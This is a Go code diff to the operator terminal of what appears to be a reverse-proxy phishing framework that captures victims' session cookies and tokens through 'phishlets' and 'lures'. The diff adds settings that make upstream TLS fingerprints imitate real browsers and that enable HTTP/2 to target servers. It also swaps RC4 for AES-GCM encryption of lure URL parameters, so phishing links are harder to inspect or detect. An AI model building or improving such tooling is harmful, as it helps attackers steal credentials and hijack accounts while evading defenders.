@@ -2,7 +2,10 @@ package core
 
 import (
 	"bufio"
-	"crypto/rc4"
+	"crypto/aes"
+	"crypto/cipher"
+	crand "crypto/rand"
+	"crypto/sha256"
 	"encoding/base64"
 	"encoding/csv"
 	"encoding/json"
@@ -25,6 +28,7 @@ import (
 
 	"github.com/chzyer/readline"
 	"github.com/fatih/color"
+	"golang.org/x/crypto/pbkdf2"
 )
 
 const (
@@ -192,8 +196,32 @@ func (t *Terminal) handleConfig(args []string) error {
 			gophishInsecure = "true"
 		}
 
-		keys := []string{"domain", "external_ipv4", "bind_ipv4", "https_port", "dns_port", "unauth_url", "autocert", "gophish admin_url", "gophish api_key", "gophish insecure"}
-		vals := []string{t.cfg.general.Domain, t.cfg.general.ExternalIpv4, t.cfg.general.BindIpv4, strconv.Itoa(t.cfg.general.HttpsPort), strconv.Itoa(t.cfg.general.DnsPort), t.cfg.general.UnauthUrl, autocertOnOff, t.cfg.GetGoPhishAdminUrl(), t.cfg.GetGoPhishApiKey(), gophishInsecure}
+		upstreamH2 := "off"
+		if t.cfg.GetUpstreamH2() {
+			upstreamH2 = "on"
+		}
+
+		keys := []string{
+			"domain", "external_ipv4", "bind_ipv4", "https_port", "dns_port",
+			"unauth_url", "autocert",
+			"fingerprint", "upstream_h2", "lure_enc_key",
+			"gophish admin_url", "gophish api_key", "gophish insecure",
+		}
+		vals := []string{
+			t.cfg.general.Domain,
+			t.cfg.general.ExternalIpv4,
+			t.cfg.general.BindIpv4,
+			strconv.Itoa(t.cfg.general.HttpsPort),
+			strconv.Itoa(t.cfg.general.DnsPort),
+			t.cfg.general.UnauthUrl,
+			autocertOnOff,
+			t.cfg.GetFingerprint(),
+			upstreamH2,
+			maskLureKey(t.cfg.GetLureEncKey()),
+			t.cfg.GetGoPhishAdminUrl(),
+			t.cfg.GetGoPhishApiKey(),
+			gophishInsecure,
+		}
 		log.Printf("\n%s\n", AsRows(keys, vals))
 		return nil
 	} else if pn == 2 {
@@ -226,6 +254,21 @@ func (t *Terminal) handleConfig(args []string) error {
 				t.manageCertificates(true)
 				return nil
 			}
+		case "fingerprint":
+			return t.cfg.SetFingerprint(args[1])
+		case "upstream_h2":
+			switch strings.ToLower(args[1]) {
+			case "on", "true":
+				t.cfg.SetUpstreamH2(true)
+				return nil
+			case "off", "false":
+				t.cfg.SetUpstreamH2(false)
+				return nil
+			default:
+				return fmt.Errorf("upstream_h2: expected on/off, got %q", args[1])
+			}
+		case "lure_enc_key":
+			return t.cfg.SetLureEncKey(args[1])
 		case "gophish":
 			switch args[1] {
 			case "test":
@@ -464,8 +507,6 @@ func (t *Terminal) handleSessions(args []string) error {
 
 				if len(s.CookieTokens) > 0 || len(s.BodyTokens) > 0 || len(s.HttpTokens) > 0 {
 					if len(s.BodyTokens) > 0 || len(s.HttpTokens) > 0 {
-						//var str_tokens string
-
 						tkeys := []string{}
 						tvals := []string{}
 
@@ -704,7 +745,6 @@ func (t *Terminal) handleLures(args []string) error {
 	yellow := color.New(color.FgYellow)
 	higreen := color.New(color.FgHiGreen)
 	green := color.New(color.FgGreen)
-	//hiwhite := color.New(color.FgHiWhite)
 	hcyan := color.New(color.FgHiCyan)
 	cyan := color.New(color.FgCyan)
 	dgray := color.New(color.FgHiBlack)
@@ -713,7 +753,6 @@ func (t *Terminal) handleLures(args []string) error {
 	pn := len(args)
 
 	if pn == 0 {
-		// list lures
 		t.output("%s", t.sprintLures())
 		return nil
 	}
@@ -805,7 +844,6 @@ func (t *Terminal) handleLures(args []string) error {
 						}
 
 					} else {
-						// params present
 						for n := 2; n < pn; n++ {
 							val := args[n]
 
@@ -1161,7 +1199,14 @@ func (t *Terminal) monitorLurePause() {
 func (t *Terminal) createHelp() {
 	h, _ := NewHelp()
 	h.AddCommand("config", "general", "manage general configuration", "Shows values of all configuration variables and allows to change them.", LAYER_TOP,
-		readline.PcItem("config", readline.PcItem("domain"), readline.PcItem("ipv4", readline.PcItem("external"), readline.PcItem("bind")), readline.PcItem("unauth_url"), readline.PcItem("autocert", readline.PcItem("on"), readline.PcItem("off")),
+		readline.PcItem("config",
+			readline.PcItem("domain"),
+			readline.PcItem("ipv4", readline.PcItem("external"), readline.PcItem("bind")),
+			readline.PcItem("unauth_url"),
+			readline.PcItem("autocert", readline.PcItem("on"), readline.PcItem("off")),
+			readline.PcItem("fingerprint", readline.PcItem("chrome"), readline.PcItem("firefox"), readline.PcItem("safari"), readline.PcItem("ios"), readline.PcItem("randomized")),
+			readline.PcItem("upstream_h2", readline.PcItem("on"), readline.PcItem("off")),
+			readline.PcItem("lure_enc_key"),
 			readline.PcItem("gophish", readline.PcItem("admin_url"), readline.PcItem("api_key"), readline.PcItem("insecure", readline.PcItem("true"), readline.PcItem("false")), readline.PcItem("test"))))
 	h.AddSubCommand("config", nil, "", "show all configuration variables")
 	h.AddSubCommand("config", []string{"domain"}, "domain <domain>", "set base domain for all phishlets (e.g. evilsite.com)")
@@ -1170,6 +1215,9 @@ func (t *Terminal) createHelp() {
 	h.AddSubCommand("config", []string{"ipv4", "bind"}, "ipv4 bind <ipv4_address>", "set ipv4 bind address of the current server")
 	h.AddSubCommand("config", []string{"unauth_url"}, "unauth_url <url>", "change the url where all unauthorized requests will be redirected to")
 	h.AddSubCommand("config", []string{"autocert"}, "autocert <on|off>", "enable or disable the automated certificate retrieval from letsencrypt")
+	h.AddSubCommand("config", []string{"fingerprint"}, "fingerprint <chrome|firefox|safari|ios|randomized>", "set TLS ClientHello fingerprint profile for outbound upstream connections")
+	h.AddSubCommand("config", []string{"upstream_h2"}, "upstream_h2 <on|off>", "enable or disable HTTP/2 for the upstream (target server) leg")
+	h.AddSubCommand("config", []string{"lure_enc_key"}, "lure_enc_key <secret>", "set PBKDF2 secret used to AES-GCM encrypt lure parameters (min 16 chars)")
 	h.AddSubCommand("config", []string{"gophish", "admin_url"}, "gophish admin_url <url>", "set up the admin url of a gophish instance to communicate with (e.g. https://gophish.domain.com:7777)")
 	h.AddSubCommand("config", []string{"gophish", "api_key"}, "gophish api_key <key>", "set up the api key for the gophish instance to communicate with")
 	h.AddSubCommand("config", []string{"gophish", "insecure"}, "gophish insecure <true|false>", "enable or disable the verification of gophish tls certificate (set to `true` if using self-signed certificate)")
@@ -1287,9 +1335,6 @@ func (t *Terminal) cookieTokensToJSON(tokens map[string]map[string]*database.Coo
 			}
 			if domain[:1] == "." {
 				c.HostOnly = false
-				// c.Domain = domain[1:] - bug support no longer needed
-				// NOTE: EditThisCookie was phased out in Chrome as it did not upgrade to manifest v3. The extension had a bug that I had to support to make the exported cookies work for !hostonly cookies.
-				// Use StorageAce extension from now on: https://chromewebstore.google.com/detail/storageace/cpbgcbmddckpmhfbdckeolkkhkjjmplo
 			} else {
 				c.HostOnly = true
 			}
@@ -1326,9 +1371,6 @@ func (t *Terminal) manageCertificates(verbose bool) {
 	if !t.p.developer {
 		if t.cfg.IsAutocertEnabled() {
 			hosts := t.p.cfg.GetActiveHostnames("")
-			//wc_host := t.p.cfg.GetWildcardHostname()
-			//hosts := []string{wc_host}
-			//hosts = append(hosts, t.p.cfg.GetActiveHostnames("")...)
 			if verbose {
 				log.Info("obtaining and setting up %d TLS certificates - please wait up to 60 seconds...", len(hosts))
 			}
@@ -1434,7 +1476,6 @@ func (t *Terminal) sprintLures() string {
 	cyan := color.New(color.FgCyan)
 	hcyan := color.New(color.FgHiCyan)
 	white := color.New(color.FgHiWhite)
-	//n := 0
 	cols := []string{"id", "phishlet", "hostname", "path", "redirector", "redirect_url", "paused", "og"}
 	var rows [][]string
 	for n, l := range t.cfg.lures {
@@ -1537,7 +1578,6 @@ func (t *Terminal) importParamsFromFile(base_url string, path string) ([]string,
 		for fs.Scan() {
 			n += 1
 			l := fs.Text()
-			// remove comments
 			if n := strings.Index(l, ";"); n > -1 {
 				l = l[:n]
 			}
@@ -1629,35 +1669,6 @@ func (t *Terminal) importParamsFromFile(base_url string, path string) ([]string,
 				ret_params = append(ret_params, map_params)
 			}
 		}
-
-		/*
-			r := json.NewDecoder(bufio.NewReader(f))
-
-			t, err := r.Token()
-			if err != nil {
-				return ret, ret_params, err
-			}
-			if s, ok := t.(string); ok && s == "[" {
-				for r.More() {
-					t, err := r.Token()
-					if err != nil {
-						return ret, ret_params, err
-					}
-
-					if s, ok := t.(string); ok && s == "{" {
-						for r.More() {
-							t, err := r.Token()
-							if err != nil {
-								return ret, ret_params, err
-							}
-
-
-						}
-					}
-				}
-			} else {
-				return ret, ret_params, fmt.Errorf("array of parameters not found")
-			}*/
 	}
 	return ret, ret_params, nil
 }
@@ -1762,26 +1773,22 @@ func (t *Terminal) exportPhishUrls(export_path string, phish_urls []string, phis
 	return nil
 }
 
+// createPhishUrl now uses AES-256-GCM (PBKDF2-derived key) instead of RC4.
+// Format: <base_url>?<random_key>=<base64url(version|salt|nonce|ciphertext)>
 func (t *Terminal) createPhishUrl(base_url string, params *url.Values) string {
 	var ret string = base_url
 	if len(*params) > 0 {
 		key_arg := strings.ToLower(GenRandomString(rand.Intn(3) + 1))
-
-		enc_key := GenRandomAlphanumString(8)
 		dec_params := params.Encode()
 
-		var crc byte
-		for _, c := range dec_params {
-			crc += byte(c)
+		secret := []byte(t.cfg.GetLureEncKey())
+		enc_b64, err := EncryptLureParams(secret, []byte(dec_params))
+		if err != nil {
+			log.Error("createPhishUrl: encrypt params: %v", err)
+			return base_url
 		}
 
-		c, _ := rc4.NewCipher([]byte(enc_key))
-		enc_params := make([]byte, len(dec_params)+1)
-		c.XORKeyStream(enc_params[1:], []byte(dec_params))
-		enc_params[0] = crc
-
-		key_val := enc_key + base64.RawURLEncoding.EncodeToString([]byte(enc_params))
-		ret += "?" + key_arg + "=" + key_val
+		ret += "?" + key_arg + "=" + enc_b64
 	}
 	return ret
 }
@@ -1793,9 +1800,97 @@ func (t *Terminal) sprintVar(k string, v string) string {
 
 func (t *Terminal) filterInput(r rune) (rune, bool) {
 	switch r {
-	// block CtrlZ feature
 	case readline.CharCtrlZ:
 		return r, false
 	}
 	return r, true
+}
+
+// -----------------------------------------------------------------------------
+// Lure parameter crypto (AES-256-GCM, PBKDF2-HMAC-SHA256)
+// Package-level so parser.go can share the same implementation.
+// Move these into core/lure_crypto.go if you want them alongside the Parser
+// methods — the Parser methods should just delegate to these.
+// -----------------------------------------------------------------------------
+
+const (
+	lureCipherVersion = 0x02
+	lureSaltLen       = 16
+	lureNonceLen      = 12
+	lureKeyLen        = 32
+	lurePBKDF2Iter    = 100000
+)
+
+// EncryptLureParams produces base64url(version | salt | nonce | ct).
+func EncryptLureParams(secret []byte, plain []byte) (string, error) {
+	salt := make([]byte, lureSaltLen)
+	if _, err := io.ReadFull(crand.Reader, salt); err != nil {
+		return "", err
+	}
+
+	key := pbkdf2.Key(secret, salt, lurePBKDF2Iter, lureKeyLen, sha256.New)
+	block, err := aes.NewCipher(key)
+	if err != nil {
+		return "", err
+	}
+	gcm, err := cipher.NewGCM(block)
+	if err != nil {
+		return "", err
+	}
+
+	nonce := make([]byte, gcm.NonceSize())
+	if _, err := io.ReadFull(crand.Reader, nonce); err != nil {
+		return "", err
+	}
+
+	ct := gcm.Seal(nil, nonce, plain, nil)
+
+	out := make([]byte, 0, 1+lureSaltLen+len(nonce)+len(ct))
+	out = append(out, lureCipherVersion)
+	out = append(out, salt...)
+	out = append(out, nonce...)
+	out = append(out, ct...)
+
+	return base64.RawURLEncoding.EncodeToString(out), nil
+}
+
+// DecryptLureParams reverses EncryptLureParams.
+func DecryptLureParams(secret []byte, s string) ([]byte, error) {
+	raw, err := base64.RawURLEncoding.DecodeString(s)
+	if err != nil {
+		return nil, fmt.Errorf("lure: base64: %w", err)
+	}
+	if len(raw) == 0 {
+		return nil, fmt.Errorf("lure: empty payload")
+	}
+	if raw[0] != lureCipherVersion {
+		return nil, fmt.Errorf("lure: unsupported cipher version 0x%02x", raw[0])
+	}
+	if len(raw) < 1+lureSaltLen+lureNonceLen {
+		return nil, fmt.Errorf("lure: truncated payload")
+	}
+
+	salt := raw[1 : 1+lureSaltLen]
+	nonce := raw[1+lureSaltLen : 1+lureSaltLen+lureNonceLen]
+	ct := raw[1+lureSaltLen+lureNonceLen:]
+
+	key := pbkdf2.Key(secret, salt, lurePBKDF2Iter, lureKeyLen, sha256.New)
+	block, err := aes.NewCipher(key)
+	if err != nil {
+		return nil, err
+	}
+	gcm, err := cipher.NewGCM(block)
+	if err != nil {
+		return nil, err
+	}
+
+	return gcm.Open(nil, nonce, ct, nil)
+}
+
+// maskLureKey shows first 8 chars + "..." for terminal display.
+func maskLureKey(k string) string {
+	if len(k) <= 8 {
+		return "****"
+	}
+	return k[:8] + "..."
 }
